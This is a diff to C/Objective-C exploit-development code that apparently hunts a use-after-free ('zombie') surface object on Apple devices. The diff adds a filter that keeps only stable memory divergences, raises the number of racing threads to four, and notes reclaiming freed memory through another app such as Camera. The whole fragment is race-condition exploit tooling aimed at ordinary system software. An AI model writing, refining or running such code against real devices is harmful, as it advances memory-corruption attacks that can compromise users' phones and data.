@@ -58,9 +58,10 @@
 #import <unistd.h>
 extern char **environ;
 
-#define P194_BUILD   @"p194-zombiehunt-v2p5-childguest"
+#define P194_BUILD   @"p194-zombiehunt-v3-settlefilter"
 #define P194_ATTEMPTS 3
-#define P194_SECONDS  8
+#define P194_SECONDS  10
+#define P194_RACERS    4
 #define P194_ROUNDS   8
 #define P194_SOCKETS  2048
 
@@ -155,7 +156,21 @@ static void *p194_r1(void *u) {
         uint64_t q0 = 0;
         if (!fb || p194_rq((volatile uint64_t *)fb, &q0) != 0) { CFRelease(f); continue; }
         if (q0 == p194_magic(sid)) { atomic_fetch_add(&s->intact, 1); CFRelease(f); continue; }
-        /* DIVERGENCE: capture, hold the reference, stop the world */
+        /* v3 SETTLE FILTER: the v2.5 runs showed 6/6 captures were mid-fill
+           recycles — R2's NEXT create reusing the id before its fill lands.
+           Those self-heal: within ~tens of us q0 becomes magic(sid). A true
+           zombie (freed object handed back) stays zero/foreign. Spin briefly
+           and only capture the STABLE divergence. */
+        {
+            int healed = 0;
+            for (int spin = 0; spin < 2000 && !atomic_load(&s->stop); spin++) {
+                uint64_t q = 0;
+                if (p194_rq((volatile uint64_t *)fb, &q) != 0) break;
+                if (q == p194_magic(sid)) { healed = 1; break; }
+            }
+            if (healed) { atomic_fetch_add(&s->intact, 1); CFRelease(f); continue; }
+        }
+        /* STABLE divergence: capture, hold the reference, stop the world */
         volatile uint64_t *w = (volatile uint64_t *)fb;
         for (int k = 0; k < 8; k++) s->dump[k] = w[k];
         s->z_rt = p194_sfGetID ? p194_sfGetID(f) : sid;
@@ -297,10 +312,11 @@ static pid_t p194_spawn_guest(void) {
 
     /* ---- S1: threaded capture + discriminate (up to P194_ATTEMPTS races) ---- */
     pid_t guest = p194_spawn_guest();
-    L([NSString stringWithFormat:@"guest child: %s (pid %d) — churns 0x4B1D-tiled surfaces in its own task for ~120 s",
-       guest > 0 ? @"SPAWNED" : @"spawn FAILED (running without the child guest)",
-       (int)guest]);
-    if (guest > 0) usleep(300000);   /* let the churn ramp before the race */
+    L([NSString stringWithFormat:@"guest child: %@ (posix_spawn rc=%d) — if FAILED this is the sandbox exec denial "
+       @"(the 28951 law: apps cannot exec on these trains); the guest-magic detector stays armed for a real "
+       @"foreground guest (e.g. the Camera app) instead",
+       guest > 0 ? [NSString stringWithFormat:@"SPAWNED pid %d", (int)guest] : @"spawn FAILED",
+       guest > 0 ? 0 : -(int)guest]);
     void *zombie = NULL; uint32_t zsid = 0; void *zbase = NULL;
     uint64_t foreignDump[8] = {0};
     uint32_t z_rt = 0, z_sz = 0;
@@ -309,13 +325,14 @@ static pid_t p194_spawn_guest(void) {
         atomic_store(&sh->stop, false);
         L([NSString stringWithFormat:@"--- S1 attempt %d/%d: threaded race, %d s ---",
            att + 1, P194_ATTEMPTS, P194_SECONDS]);
-        pthread_t t1, t2;
-        pthread_create(&t1, NULL, p194_r1, sh);
+        pthread_t t1[P194_RACERS], t2;
+        for (int i = 0; i < P194_RACERS; i++) pthread_create(&t1[i], NULL, p194_r1, sh);
         pthread_create(&t2, NULL, p194_r2, sh);
         time_t deadline = time(NULL) + P194_SECONDS;
         while (time(NULL) < deadline && !atomic_load(&sh->stop)) usleep(20000);
         atomic_store(&sh->stop, true);
-        pthread_join(t1, NULL); pthread_join(t2, NULL);
+        for (int i = 0; i < P194_RACERS; i++) pthread_join(t1[i], NULL);
+        pthread_join(t2, NULL);
         L([NSString stringWithFormat:@"  racer: lookups=%llu nulls=%llu intact=%llu captured=%s",
            (unsigned long long)atomic_load(&sh->lookups),
            (unsigned long long)atomic_load(&sh->nulls),
